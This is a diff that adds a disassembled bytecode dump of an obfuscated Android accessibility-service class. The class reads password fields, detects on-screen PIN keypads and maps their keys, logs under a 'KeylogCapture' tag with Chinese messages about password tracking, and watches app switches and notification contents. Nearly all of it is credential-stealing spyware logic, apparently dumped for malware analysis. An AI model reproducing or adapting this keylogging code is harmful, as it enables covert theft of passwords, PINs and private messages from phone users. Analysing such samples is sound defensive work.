@@ -1,0 +1,4382 @@
+### z/S9->awabjxeyau(Landroid/view/accessibility/AccessibilityNodeInfo;I)I  [insns=0x745aa units=359 gap=424 bad=0]
+0000: move-object/from16 v1, v16
+0002: move-object/from16 v0, v17
+0004: move/from16 v2, v18
+0006: const/16 v3, #8
+0008: if-le v2, v3, ->000c
+000a: goto/16 ->0165
+000c: invoke-virtual {v0}, android/view/accessibility/AccessibilityNodeInfo->isPassword()Z
+000f: move-result v4
+0010: const-string v5, ''
+0012: if-eqz v4, ->002c
+0014: invoke-virtual {v0}, android/view/accessibility/AccessibilityNodeInfo->getText()Ljava/lang/CharSequence;
+0017: move-result-object v4
+0018: if-eqz v4, ->0020
+001a: invoke-virtual {v4}, java/lang/Object->toString()Ljava/lang/String;
+001d: move-result-object v4
+001e: if-nez v4, ->0021
+0020: move-object v4, v5
+0021: invoke-virtual {v4}, java/lang/String->length()I
+0024: move-result v6
+0025: if-lez v6, ->002c
+0027: invoke-virtual {v4}, java/lang/String->length()I
+002a: move-result v0
+002b: return v0
+002c: invoke-virtual {v0}, android/view/accessibility/AccessibilityNodeInfo->getText()Ljava/lang/CharSequence;
+002f: move-result-object v4
+0030: if-eqz v4, ->0038
+0032: invoke-virtual {v4}, java/lang/Object->toString()Ljava/lang/String;
+0035: move-result-object v4
+0036: if-nez v4, ->0039
+0038: move-object v4, v5
+0039: invoke-virtual {v4}, java/lang/String->length()I
+003c: move-result v6
+003d: const/16 v7, #13
+003f: const/4 v9, #1
+0040: if-lez v6, ->0072
+0042: invoke-virtual {v4}, java/lang/String->length()I
+0045: move-result v6
+0046: if-gt v9, v6, ->0072
+0048: if-ge v6, v7, ->0072
+004a: const/4 v6, #0
+004b: const/4 v10, #0
+004c: invoke-virtual {v4}, java/lang/String->length()I
+004f: move-result v11
+0050: if-ge v6, v11, ->0069
+0052: invoke-virtual {v4,v6}, java/lang/String->charAt(I)C
+0055: move-result v11
+0056: iget-object v12, v1, z/S9->bsu:[C
+0058: array-length v13, v12
+0059: const/4 v14, #0
+005a: if-ge v14, v13, ->0066
+005c: aget-char v15, v12, v14
+005e: if-ne v15, v11, ->0063
+0060: add-int/lit8 v10, v10, #1
+0062: goto ->0066
+0063: add-int/lit8 v14, v14, #1
+0065: goto ->005a
+0066: add-int/lit8 v6, v6, #1
+0068: goto ->004c
+0069: if-lez v10, ->0072
+006b: invoke-virtual {v4}, java/lang/String->length()I
+006e: move-result v4
+006f: if-ne v10, v4, ->0072
+0071: return v10
+0072: invoke-virtual {v0}, android/view/accessibility/AccessibilityNodeInfo->getChildCount()I
+0075: move-result v4
+0076: const/4 v6, #4
+0077: if-gt v6, v4, ->0140
+0079: if-ge v4, v7, ->0140
+007b: invoke-virtual {v0}, android/view/accessibility/AccessibilityNodeInfo->isClickable()Z
+007e: move-result v4
+007f: if-nez v4, ->0140
+0081: new-instance v4, Landroid/graphics/Rect;
+0083: invoke-direct {v4}, android/graphics/Rect-><init>()V
+0086: invoke-virtual {v0}, android/view/accessibility/AccessibilityNodeInfo->getChildCount()I
+0089: move-result v7
+008a: const/4 v10, #0
+008b: const/4 v11, #0
+008c: const/4 v12, #0
+008d: if-ge v10, v7, ->0137
+008f: invoke-virtual {v0,v10}, android/view/accessibility/AccessibilityNodeInfo->getChild(I)Landroid/view/accessibility/AccessibilityNodeInfo;
+0092: move-result-object v13
+0093: if-nez v13, ->0097
+0095: goto/16 ->012f
+0097: new-instance v14, Landroid/graphics/Rect;
+0099: invoke-direct {v14}, android/graphics/Rect-><init>()V
+009c: invoke-virtual {v13,v14}, android/view/accessibility/AccessibilityNodeInfo->getBoundsInScreen(Landroid/graphics/Rect;)V
+009f: if-nez v10, ->00a8
+00a1: invoke-virtual {v4,v14}, android/graphics/Rect->set(Landroid/graphics/Rect;)V
+00a4: goto ->00a8
+00a5: move-exception v0
+00a6: goto/16 ->0133
+00a8: invoke-virtual {v14}, android/graphics/Rect->width()I
+00ab: move-result v15
+00ac: if-gt v3, v15, ->012c
+00ae: const/16 v8, #101
+00b0: if-ge v15, v8, ->012c
+00b2: invoke-virtual {v14}, android/graphics/Rect->height()I
+00b5: move-result v15
+00b6: if-gt v3, v15, ->012c
+00b8: if-ge v15, v8, ->012c
+00ba: invoke-virtual {v14}, android/graphics/Rect->width()I
+00bd: move-result v8
+00be: invoke-virtual {v4}, android/graphics/Rect->width()I
+00c1: move-result v15
+00c2: sub-int/2addr v8, v15
+00c3: invoke-static {v8}, java/lang/Math->abs(I)I
+00c6: move-result v8
+00c7: const/16 v15, #10
+00c9: if-ge v8, v15, ->012c
+00cb: invoke-virtual {v14}, android/graphics/Rect->height()I
+00ce: move-result v8
+00cf: invoke-virtual {v4}, android/graphics/Rect->height()I
+00d2: move-result v14
+00d3: sub-int/2addr v8, v14
+00d4: invoke-static {v8}, java/lang/Math->abs(I)I
+00d7: move-result v8
+00d8: if-ge v8, v15, ->012c
+00da: add-int/lit8 v11, v11, #1
+00dc: invoke-virtual {v13}, android/view/accessibility/AccessibilityNodeInfo->isSelected()Z
+00df: move-result v8
+00e0: if-nez v8, ->00eb
+00e2: invoke-virtual {v13}, android/view/accessibility/AccessibilityNodeInfo->isChecked()Z
+00e5: move-result v8
+00e6: if-eqz v8, ->00e9
+00e8: goto ->00eb
+00e9: const/4 v8, #0
+00ea: goto ->00ec
+00eb: move v8, v9
+00ec: invoke-virtual {v13}, android/view/accessibility/AccessibilityNodeInfo->getContentDescription()Ljava/lang/CharSequence;
+00ef: move-result-object v14
+00f0: if-eqz v14, ->00f8
+00f2: invoke-virtual {v14}, java/lang/Object->toString()Ljava/lang/String;
+00f5: move-result-object v14
+00f6: if-nez v14, ->00f9
+00f8: move-object v14, v5
+00f9: invoke-virtual {v13}, android/view/accessibility/AccessibilityNodeInfo->getText()Ljava/lang/CharSequence;
+00fc: move-result-object v15
+00fd: if-eqz v15, ->0105
+00ff: invoke-virtual {v15}, java/lang/Object->toString()Ljava/lang/String;
+0102: move-result-object v15
+0103: if-nez v15, ->0106
+0105: move-object v15, v5
+0106: if-nez v8, ->012a
+0108: invoke-virtual {v14}, java/lang/String->length()I
+010b: move-result v8
+010c: if-lez v8, ->010f
+010e: goto ->012a
+010f: invoke-virtual {v15}, java/lang/String->length()I
+0112: move-result v8
+0113: if-lez v8, ->0116
+0115: goto ->012a
+0116: invoke-virtual {v13}, android/view/accessibility/AccessibilityNodeInfo->getClassName()Ljava/lang/CharSequence;
+0119: move-result-object v8
+011a: if-eqz v8, ->012c
+011c: invoke-virtual {v8}, java/lang/Object->toString()Ljava/lang/String;
+011f: move-result-object v8
+0120: if-eqz v8, ->012c
+0122: const-string v14, 'Filled'
+0124: invoke-static {v8,v14}, kotlin/text/StringsKt->acgpossk(Ljava/lang/CharSequence;Ljava/lang/CharSequence;)Z
+0127: move-result v8
+0128: if-ne v8, v9, ->012c
+012a: add-int/lit8 v12, v12, #1
+012c: invoke-virtual {v13}, android/view/accessibility/AccessibilityNodeInfo->recycle()V
+012f: add-int/lit8 v10, v10, #1
+0131: goto/16 ->008d
+0133: invoke-virtual {v13}, android/view/accessibility/AccessibilityNodeInfo->recycle()V
+0136: throw v0
+0137: if-lt v11, v6, ->0140
+0139: invoke-virtual {v0}, android/view/accessibility/AccessibilityNodeInfo->getChildCount()I
+013c: move-result v3
+013d: if-ne v11, v3, ->0140
+013f: return v12
+0140: invoke-virtual {v0}, android/view/accessibility/AccessibilityNodeInfo->getChildCount()I
+0143: move-result v3
+0144: const/4 v8, #0
+0145: if-ge v8, v3, ->0165
+0147: invoke-virtual {v0,v8}, android/view/accessibility/AccessibilityNodeInfo->getChild(I)Landroid/view/accessibility/AccessibilityNodeInfo;
+014a: move-result-object v4
+014b: if-nez v4, ->014e
+014d: goto ->015d
+014e: add-int/lit8 v5, v2, #1
+0150: invoke-direct {v1,v4,v5}, z/S9->awabjxeyau(Landroid/view/accessibility/AccessibilityNodeInfo;I)I
+0153: move-result v5
+0154: if-ltz v5, ->015a
+0156: invoke-virtual {v4}, android/view/accessibility/AccessibilityNodeInfo->recycle()V
+0159: return v5
+015a: invoke-virtual {v4}, android/view/accessibility/AccessibilityNodeInfo->recycle()V
+015d: add-int/lit8 v8, v8, #1
+015f: goto ->0145
+0160: move-exception v0
+0161: invoke-virtual {v4}, android/view/accessibility/AccessibilityNodeInfo->recycle()V
+0164: throw v0
+0165: const/4 v0, #-1
+0166: return v0
+
+### z/S9->ek(Lkotlin/jvm/functions/Function1;)V  [insns=0x748fa units=3 gap=3 bad=0]
+0000: iput-object v1, v0, z/S9->adwzbugqk:Lkotlin/jvm/functions/Function1;
+0002: return-void 
+
+### z/S9->cl()Z  [insns=0x74900 units=3 gap=3 bad=0]
+0000: iget-boolean v0, v1, z/S9->abwuff:Z
+0002: return v0
+
+### z/S9->dgnkjysop(Lz/S9;Ljava/lang/String;)V  [insns=0x74906 units=4 gap=4 bad=0]
+0000: invoke-direct {v0,v1}, z/S9->bej(Ljava/lang/String;)V
+0003: return-void 
+
+### z/S9->cffijftn(Ljava/lang/String;Ljava/lang/String;ZLjava/lang/String;Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;II)V  [insns=0x7490e units=114 gap=114 bad=0]
+0000: const/4 v0, #0
+0001: const/4 v1, #1
+0002: if-nez v5, ->000c
+0004: invoke-direct {v2,v6}, z/S9->cnuu(Ljava/lang/String;)Z
+0007: move-result v6
+0008: if-eqz v6, ->000c
+000a: move v6, v1
+000b: goto ->000d
+000c: move v6, v0
+000d: if-nez v5, ->0014
+000f: if-eqz v6, ->0012
+0011: goto ->0014
+0012: move v6, v5
+0013: goto ->0016
+0014: move v0, v1
+0015: goto ->0012
+0016: invoke-direct {v2,v3}, z/S9->bvkuyawo(Ljava/lang/String;)Ljava/lang/String;
+0019: move-result-object v5
+001a: invoke-direct {v2,v8,v7,v9}, z/S9->dv(Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;)Ljava/lang/String;
+001d: move-result-object v9
+001e: if-eqz v0, ->005a
+0020: invoke-direct {v2,v7}, z/S9->cvcu(Ljava/lang/String;)Ljava/lang/String;
+0023: move-result-object v7
+0024: if-gtz v10, ->0028
+0026: if-lez v11, ->0030
+0028: move-object v6, v4
+0029: move-object v9, v7
+002a: move v7, v10
+002b: move-object v4, v3
+002c: move-object v10, v8
+002d: move v8, v11
+002e: move-object v3, v2
+002f: goto ->0056
+0030: invoke-interface {v9}, java/lang/CharSequence->length()I
+0033: move-result v7
+0034: if-lez v7, ->0055
+0036: invoke-direct {v2,v9}, z/S9->chkr(Ljava/lang/String;)Z
+0039: move-result v7
+003a: if-nez v7, ->0071
+003c: if-eqz v6, ->0042
+003e: const-string v7, 'password_field'
+0040: move-object v8, v7
+0041: goto ->0045
+0042: const-string v7, 'hint_keyword'
+0044: goto ->0040
+0045: if-eqz v6, ->004f
+0047: const/16 v6, #90
+0049: move-object v7, v9
+004a: move v9, v6
+004b: move-object v6, v4
+004c: move-object v4, v3
+004d: move-object v3, v2
+004e: goto ->0052
+004f: const/16 v6, #70
+0051: goto ->0049
+0052: invoke-direct/range {v3..v9}, z/S9->eoowdtybt(Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;I)V
+0055: return-void 
+0056: invoke-direct/range {v3..v10}, z/S9->euw(Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;IILjava/lang/String;Ljava/lang/String;)V
+0059: return-void 
+005a: move-object v6, v4
+005b: move-object v7, v9
+005c: move-object v4, v3
+005d: move-object v3, v2
+005e: invoke-interface {v7}, java/lang/CharSequence->length()I
+0061: move-result v8
+0062: if-lez v8, ->0071
+0064: invoke-direct {v2,v7}, z/S9->chkr(Ljava/lang/String;)Z
+0067: move-result v8
+0068: if-nez v8, ->0071
+006a: const-string v8, 'universal_capture'
+006c: const/16 v9, #50
+006e: invoke-direct/range {v3..v9}, z/S9->eoowdtybt(Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;I)V
+0071: return-void 
+
+### z/S9->ecwq()V  [insns=0x749f2 units=17 gap=17 bad=0]
+0000: const/4 v0, #0
+0001: iput-boolean v0, v2, z/S9->bidzel:Z
+0003: const-string v1, ''
+0005: iput-object v1, v2, z/S9->bjbfx:Ljava/lang/String;
+0007: iput v0, v2, z/S9->bjszptugg:I
+0009: iget-object v1, v2, z/S9->bsocljmojg:Ljava/util/Map;
+000b: invoke-interface {v1}, java/util/Map->clear()V
+000e: iput v0, v2, z/S9->bqyxran:I
+0010: return-void 
+
+### z/S9->edffbjho()V  [insns=0x74a14 units=37 gap=37 bad=0]
+0000: iget-object v0, v1, z/S9->ap:Ljava/lang/StringBuilder;
+0002: invoke-static {v0}, kotlin/text/StringsKt->aatfw(Ljava/lang/StringBuilder;)V
+0005: const-string v0, ''
+0007: iput-object v0, v1, z/S9->ajtwyktop:Ljava/lang/String;
+0009: iput-object v0, v1, z/S9->aklt:Ljava/lang/String;
+000b: iput-object v0, v1, z/S9->anhzavru:Ljava/lang/String;
+000d: const-string v0, 'unknown'
+000f: iput-object v0, v1, z/S9->apnge:Ljava/lang/String;
+0011: const/16 v0, #50
+0013: iput v0, v1, z/S9->aqgh:I
+0015: iget-object v0, v1, z/S9->avhryddcoh:Ljava/util/List;
+0017: invoke-interface {v0}, java/util/List->clear()V
+001a: iget-object v0, v1, z/S9->awabjxeyau:Ljava/lang/StringBuilder;
+001c: invoke-static {v0}, kotlin/text/StringsKt->aatfw(Ljava/lang/StringBuilder;)V
+001f: iget-object v0, v1, z/S9->ay:Ljava/lang/StringBuilder;
+0021: invoke-static {v0}, kotlin/text/StringsKt->aatfw(Ljava/lang/StringBuilder;)V
+0024: return-void 
+
+### z/S9->ejqawgnbzr(Z)V  [insns=0x74a5e units=3 gap=3 bad=0]
+0000: iput-boolean v1, v0, z/S9->acgpossk:Z
+0002: return-void 
+
+### z/S9->efbt(Landroid/view/accessibility/AccessibilityNodeInfo;)Ljava/lang/String;  [insns=0x74a64 units=51 gap=60 bad=0]
+0000: if-nez v3, ->0003
+0002: goto ->0030
+0003: sget v0, android/os/Build$VERSION->SDK_INT:I
+0005: const/16 v1, #26
+0007: if-lt v0, v1, ->0022
+0009: invoke-static {v3}, z/ck->aitdjevuve(Landroid/view/accessibility/AccessibilityNodeInfo;)Ljava/lang/CharSequence;
+000c: move-result-object v0
+000d: if-eqz v0, ->0017
+000f: invoke-virtual {v0}, java/lang/Object->toString()Ljava/lang/String;
+0012: move-result-object v0
+0013: if-nez v0, ->0016
+0015: goto ->0017
+0016: return-object v0
+0017: invoke-virtual {v3}, android/view/accessibility/AccessibilityNodeInfo->getContentDescription()Ljava/lang/CharSequence;
+001a: move-result-object v3
+001b: if-eqz v3, ->0030
+001d: invoke-virtual {v3}, java/lang/Object->toString()Ljava/lang/String;
+0020: move-result-object v3
+0021: return-object v3
+0022: invoke-virtual {v3}, android/view/accessibility/AccessibilityNodeInfo->getContentDescription()Ljava/lang/CharSequence;
+0025: move-result-object v3
+0026: if-eqz v3, ->0030
+0028: invoke-virtual {v3}, java/lang/Object->toString()Ljava/lang/String;
+002b: move-result-object v3
+002c: if-nez v3, ->002f
+002e: goto ->0030
+002f: return-object v3
+0030: const-string v3, ''
+0032: return-object v3
+
+### z/S9->cnuu(Ljava/lang/String;)Z  [insns=0x74adc units=48 gap=48 bad=0]
+0000: invoke-virtual {v8}, java/lang/String->length()I
+0003: move-result v0
+0004: const/4 v1, #0
+0005: if-nez v0, ->0008
+0007: goto ->002f
+0008: sget-object v0, java/util/Locale->ROOT:Ljava/util/Locale;
+000a: invoke-virtual {v8,v0}, java/lang/String->toLowerCase(Ljava/util/Locale;)Ljava/lang/String;
+000d: move-result-object v8
+000e: const-string v0, 'toLowerCase(...)'
+0010: invoke-static {v8,v0}, kotlin/jvm/internal/Intrinsics->checkNotNullExpressionValue(Ljava/lang/Object;Ljava/lang/String;)V
+0013: sget-object v2, z/S9->ccuvjvbsoz:[Ljava/lang/String;
+0015: array-length v3, v2
+0016: move v4, v1
+0017: if-ge v4, v3, ->002f
+0019: aget-object v5, v2, v4
+001b: sget-object v6, java/util/Locale->ROOT:Ljava/util/Locale;
+001d: invoke-virtual {v5,v6}, java/lang/String->toLowerCase(Ljava/util/Locale;)Ljava/lang/String;
+0020: move-result-object v5
+0021: invoke-static {v5,v0}, kotlin/jvm/internal/Intrinsics->checkNotNullExpressionValue(Ljava/lang/Object;Ljava/lang/String;)V
+0024: invoke-static {v8,v5}, kotlin/text/StringsKt->afiwz(Ljava/lang/CharSequence;Ljava/lang/String;)Z
+0027: move-result v5
+0028: if-eqz v5, ->002c
+002a: const/4 v8, #1
+002b: return v8
+002c: add-int/lit8 v4, v4, #1
+002e: goto ->0017
+002f: return v1
+
+### z/S9->dusfpszfdb(Lz/S9;)V  [insns=0x74b3c units=6 gap=6 bad=0]
+0000: const-string v0, 'screen_off'
+0002: invoke-direct {v1,v0}, z/S9->bsocljmojg(Ljava/lang/String;)V
+0005: return-void 
+
+### z/S9->dapn(Lz/S9;Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;)V  [insns=0x74b48 units=4 gap=4 bad=0]
+0000: invoke-direct {v0,v1,v2,v3}, z/S9->ccuvjvbsoz(Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;)V
+0003: return-void 
+
+### z/S9->bd(Landroid/accessibilityservice/AccessibilityService;Ljava/lang/String;)V  [insns=0x74b50 units=209 gap=244 bad=0]
+0000: const-string v0, '密码场景结束: pkg='
+0002: const-string v1, '键盘映射: '
+0004: const-string v2, '密码场景激活: pkg='
+0006: const/4 v3, #0
+0007: invoke-virtual {v11}, android/accessibilityservice/AccessibilityService->getRootInActiveWindow()Landroid/view/accessibility/AccessibilityNodeInfo;
+000a: move-result-object v11
+000b: goto ->000d
+000c: move-object v11, v3
+000d: if-nez v11, ->0011
+000f: goto/16 ->00d0
+0011: const/4 v4, #2
+0012: const/4 v5, #0
+0013: invoke-static {v10,v11,v5,v4,v3}, z/S9->bjszptugg(Lz/S9;Landroid/view/accessibility/AccessibilityNodeInfo;IILjava/lang/Object;)Z
+0016: move-result v6
+0017: invoke-static {v10,v11,v5,v4,v3}, z/S9->bqyxran(Lz/S9;Landroid/view/accessibility/AccessibilityNodeInfo;IILjava/lang/Object;)Ljava/util/Map;
+001a: move-result-object v4
+001b: const-string v7, 'KeylogCapture'
+001d: if-eqz v6, ->008e
+001f: if-eqz v4, ->008e
+0021: invoke-interface {v4}, java/util/Map->size()I
+0024: move-result v8
+0025: const/16 v9, #9
+0027: if-lt v8, v9, ->008e
+0029: iget-boolean v0, v10, z/S9->bidzel:Z
+002b: if-eqz v0, ->0039
+002d: iget-object v0, v10, z/S9->bjbfx:Ljava/lang/String;
+002f: invoke-static {v0,v12}, kotlin/jvm/internal/Intrinsics->areEqual(Ljava/lang/Object;Ljava/lang/Object;)Z
+0032: move-result v0
+0033: if-nez v0, ->00c8
+0035: goto ->0039
+0036: move-exception v12
+0037: goto/16 ->00cc
+0039: sget-object v0, z/Hb->aatfw:Lz/Hb;
+003b: invoke-interface {v4}, java/util/Map->size()I
+003e: move-result v3
+003f: new-instance v6, Ljava/lang/StringBuilder;
+0041: invoke-direct {v6,v2}, java/lang/StringBuilder-><init>(Ljava/lang/String;)V
+0044: invoke-virtual {v6,v12}, java/lang/StringBuilder->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+0047: const-string v2, ' 指示器=✓ 键盘='
+0049: invoke-virtual {v6,v2}, java/lang/StringBuilder->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+004c: invoke-virtual {v6,v3}, java/lang/StringBuilder->append(I)Ljava/lang/StringBuilder;
+004f: const-string v2, '键'
+0051: invoke-virtual {v6,v2}, java/lang/StringBuilder->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+0054: invoke-virtual {v6}, java/lang/StringBuilder->toString()Ljava/lang/String;
+0057: move-result-object v2
+0058: invoke-virtual {v0,v7,v2}, z/Hb->adwzbugqk(Ljava/lang/String;Ljava/lang/String;)I
+005b: const/4 v2, #1
+005c: iput-boolean v2, v10, z/S9->bidzel:Z
+005e: iput-object v12, v10, z/S9->bjbfx:Ljava/lang/String;
+0060: iput v5, v10, z/S9->bjszptugg:I
+0062: iget-object v12, v10, z/S9->bsocljmojg:Ljava/util/Map;
+0064: invoke-interface {v12}, java/util/Map->clear()V
+0067: iget-object v12, v10, z/S9->bsocljmojg:Ljava/util/Map;
+0069: invoke-interface {v12,v4}, java/util/Map->putAll(Ljava/util/Map;)V
+006c: iget-object v12, v10, z/S9->bsocljmojg:Ljava/util/Map;
+006e: invoke-interface {v12}, java/util/Map->isEmpty()Z
+0071: move-result v12
+0072: if-nez v12, ->00c8
+0074: iget-object v12, v10, z/S9->bsocljmojg:Ljava/util/Map;
+0076: invoke-interface {v12}, java/util/Map->keySet()Ljava/util/Set;
+0079: move-result-object v12
+007a: invoke-static {v12}, kotlin/collections/CollectionsKt->awabjxeyau(Ljava/util/Collection;)Ljava/util/List;
+007d: move-result-object v12
+007e: new-instance v2, Ljava/lang/StringBuilder;
+0080: invoke-direct {v2,v1}, java/lang/StringBuilder-><init>(Ljava/lang/String;)V
+0083: invoke-virtual {v2,v12}, java/lang/StringBuilder->append(Ljava/lang/Object;)Ljava/lang/StringBuilder;
+0086: invoke-virtual {v2}, java/lang/StringBuilder->toString()Ljava/lang/String;
+0089: move-result-object v12
+008a: invoke-virtual {v0,v7,v12}, z/Hb->aatfw(Ljava/lang/String;Ljava/lang/String;)I
+008d: goto ->00c8
+008e: iget-boolean v1, v10, z/S9->bidzel:Z
+0090: if-eqz v1, ->00c8
+0092: iget-object v1, v10, z/S9->bjbfx:Ljava/lang/String;
+0094: invoke-static {v1,v12}, kotlin/jvm/internal/Intrinsics->areEqual(Ljava/lang/Object;Ljava/lang/Object;)Z
+0097: move-result v1
+0098: if-eqz v1, ->00c8
+009a: sget-object v1, z/Hb->aatfw:Lz/Hb;
+009c: if-eqz v4, ->00a6
+009e: invoke-interface {v4}, java/util/Map->size()I
+00a1: move-result v2
+00a2: invoke-static {v2}, java/lang/Integer->valueOf(I)Ljava/lang/Integer;
+00a5: move-result-object v3
+00a6: new-instance v2, Ljava/lang/StringBuilder;
+00a8: invoke-direct {v2,v0}, java/lang/StringBuilder-><init>(Ljava/lang/String;)V
+00ab: invoke-virtual {v2,v12}, java/lang/StringBuilder->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+00ae: const-string v12, ' indicator='
+00b0: invoke-virtual {v2,v12}, java/lang/StringBuilder->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+00b3: invoke-virtual {v2,v6}, java/lang/StringBuilder->append(Z)Ljava/lang/StringBuilder;
+00b6: const-string v12, ' keypad='
+00b8: invoke-virtual {v2,v12}, java/lang/StringBuilder->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+00bb: invoke-virtual {v2,v3}, java/lang/StringBuilder->append(Ljava/lang/Object;)Ljava/lang/StringBuilder;
+00be: invoke-virtual {v2}, java/lang/StringBuilder->toString()Ljava/lang/String;
+00c1: move-result-object v12
+00c2: invoke-virtual {v1,v7,v12}, z/Hb->aatfw(Ljava/lang/String;Ljava/lang/String;)I
+00c5: invoke-direct {v10}, z/S9->ecwq()V
+00c8: invoke-virtual {v11}, android/view/accessibility/AccessibilityNodeInfo->recycle()V
+00cb: goto ->00d0
+00cc: invoke-virtual {v11}, android/view/accessibility/AccessibilityNodeInfo->recycle()V
+00cf: throw v12
+00d0: return-void 
+
+### z/S9->cfqzbizuf(Ljava/lang/String;Ljava/lang/String;)V  [insns=0x74d38 units=92 gap=92 bad=0]
+0000: iget-boolean v0, v3, z/S9->atann:Z
+0002: const-string v1, 'app_switch'
+0004: if-eqz v0, ->0009
+0006: invoke-direct {v3,v1}, z/S9->bsu(Ljava/lang/String;)V
+0009: iget-object v0, v3, z/S9->ayvgesiiaw:Ljava/lang/StringBuilder;
+000b: invoke-interface {v0}, java/lang/CharSequence->length()I
+000e: move-result v0
+000f: if-lez v0, ->0014
+0011: invoke-direct {v3,v1}, z/S9->bsocljmojg(Ljava/lang/String;)V
+0014: iget-boolean v0, v3, z/S9->bidzel:Z
+0016: if-eqz v0, ->0023
+0018: iget-object v0, v3, z/S9->bjbfx:Ljava/lang/String;
+001a: invoke-static {v0,v5}, kotlin/jvm/internal/Intrinsics->areEqual(Ljava/lang/Object;Ljava/lang/Object;)Z
+001d: move-result v0
+001e: if-nez v0, ->0023
+0020: invoke-direct {v3}, z/S9->ecwq()V
+0023: invoke-interface {v4}, java/lang/CharSequence->length()I
+0026: move-result v0
+0027: if-lez v0, ->002e
+0029: invoke-direct {v3,v4}, z/S9->bvkuyawo(Ljava/lang/String;)Ljava/lang/String;
+002c: move-result-object v4
+002d: goto ->0030
+002e: const-string v4, ''
+0030: invoke-direct {v3,v5}, z/S9->bvkuyawo(Ljava/lang/String;)Ljava/lang/String;
+0033: move-result-object v0
+0034: iput-object v0, v3, z/S9->ajlywc:Ljava/lang/String;
+0036: invoke-interface {v4}, java/lang/CharSequence->length()I
+0039: move-result v1
+003a: if-lez v1, ->0049
+003c: sget-object v1, z/exp->aatfw:Lz/exp;
+003e: const-string v2, '离开|'
+0040: invoke-static {v2,v4}, z/rdhgeljl->acgpossk(Ljava/lang/String;Ljava/lang/String;)Ljava/lang/String;
+0043: move-result-object v4
+0044: sget-object v2, z/exp$aatfw->fpistwzdj:Lz/exp$aatfw;
+0046: invoke-virtual {v1,v4,v2}, z/exp->ahf(Ljava/lang/String;Lz/exp$aatfw;)V
+0049: sget-object v4, z/exp->aatfw:Lz/exp;
+004b: const-string v1, '打开|'
+004d: invoke-static {v1,v0}, z/rdhgeljl->acgpossk(Ljava/lang/String;Ljava/lang/String;)Ljava/lang/String;
+0050: move-result-object v0
+0051: sget-object v1, z/exp$aatfw->fpistwzdj:Lz/exp$aatfw;
+0053: invoke-virtual {v4,v0,v1}, z/exp->ahf(Ljava/lang/String;Lz/exp$aatfw;)V
+0056: sget-object v4, z/Jb->aatfw:Lz/Jb;
+0058: invoke-virtual {v4,v5}, z/Jb->bd(Ljava/lang/String;)V
+005b: return-void 
+
+### z/S9->cgr()V  [insns=0x74df0 units=20 gap=20 bad=0]
+0000: sget-object v0, z/exp->aatfw:Lz/exp;
+0002: iget-object v1, v3, z/S9->aatfw:Landroid/content/Context;
+0004: invoke-virtual {v0,v1}, z/exp->afsjusblk(Landroid/content/Context;)V
+0007: invoke-direct {v3}, z/S9->emwbvwcq()V
+000a: sget-object v0, z/Hb->aatfw:Lz/Hb;
+000c: const-string v1, 'KeylogCapture'
+000e: const-string v2, '键盘采集初始化完成（含密码追踪）'
+0010: invoke-virtual {v0,v1,v2}, z/Hb->adwzbugqk(Ljava/lang/String;Ljava/lang/String;)I
+0013: return-void 
+
+### z/S9->ccde()Z  [insns=0x74e18 units=3 gap=3 bad=0]
+0000: iget-boolean v0, v1, z/S9->acgpossk:Z
+0002: return v0
+
+### z/S9->bfbyn(I)Ljava/lang/String;  [insns=0x74e1e units=56 gap=56 bad=0]
+0000: const/4 v0, #1
+0001: if-eq v2, v0, ->0035
+0003: const/4 v0, #2
+0004: if-eq v2, v0, ->0032
+0006: const/4 v0, #4
+0007: if-eq v2, v0, ->002f
+0009: const/16 v0, #8
+000b: if-eq v2, v0, ->002c
+000d: const/16 v0, #16
+000f: if-eq v2, v0, ->0029
+0011: const/16 v0, #32
+0013: if-eq v2, v0, ->0026
+0015: const/16 v0, #64
+0017: if-eq v2, v0, ->0023
+0019: const/16 v0, #128
+001b: if-eq v2, v0, ->0020
+001d: const-string v2, '事件'
+001f: return-object v2
+0020: const-string v2, '悬停'
+0022: return-object v2
+0023: const-string v2, '通知'
+0025: return-object v2
+0026: const-string v2, '窗口'
+0028: return-object v2
+0029: const-string v2, '输入'
+002b: return-object v2
+002c: const-string v2, '聚焦'
+002e: return-object v2
+002f: const-string v2, '选择'
+0031: return-object v2
+0032: const-string v2, '长按'
+0034: return-object v2
+0035: const-string v2, '点击'
+0037: return-object v2
+
+### z/S9->ccxzei(Landroid/view/accessibility/AccessibilityEvent;Ljava/lang/String;)V  [insns=0x74e8e units=212 gap=225 bad=0]
+0000: const-string v0, '|'
+0002: sget-object v1, z/Ng->aatfw:Lz/Ng;
+0004: iget-object v2, v11, z/S9->aatfw:Landroid/content/Context;
+0006: invoke-virtual {v1,v2,v13}, z/Ng->adwzbugqk(Landroid/content/Context;Ljava/lang/String;)Z
+0009: move-result v1
+000a: if-eqz v1, ->000e
+000c: goto/16 ->00d3
+000e: invoke-direct {v11,v13}, z/S9->bvkuyawo(Ljava/lang/String;)Ljava/lang/String;
+0011: move-result-object v1
+0012: invoke-virtual {v12}, android/view/accessibility/AccessibilityRecord->getParcelableData()Landroid/os/Parcelable;
+0015: move-result-object v2
+0016: instance-of v3, v2, Landroid/app/Notification;
+0018: if-eqz v3, ->001d
+001a: check-cast v2, Landroid/app/Notification;
+001c: goto ->001e
+001d: const/4 v2, #0
+001e: const-string v3, ''
+0020: if-eqz v2, ->004a
+0022: iget-object v12, v2, android/app/Notification->extras:Landroid/os/Bundle;
+0024: if-eqz v12, ->0034
+0026: const-string v4, 'android.title'
+0028: invoke-virtual {v12,v4}, android/os/Bundle->getCharSequence(Ljava/lang/String;)Ljava/lang/CharSequence;
+002b: move-result-object v12
+002c: if-eqz v12, ->0034
+002e: invoke-virtual {v12}, java/lang/Object->toString()Ljava/lang/String;
+0031: move-result-object v12
+0032: if-nez v12, ->0035
+0034: move-object v12, v3
+0035: iget-object v2, v2, android/app/Notification->extras:Landroid/os/Bundle;
+0037: if-eqz v2, ->007c
+0039: const-string v4, 'android.text'
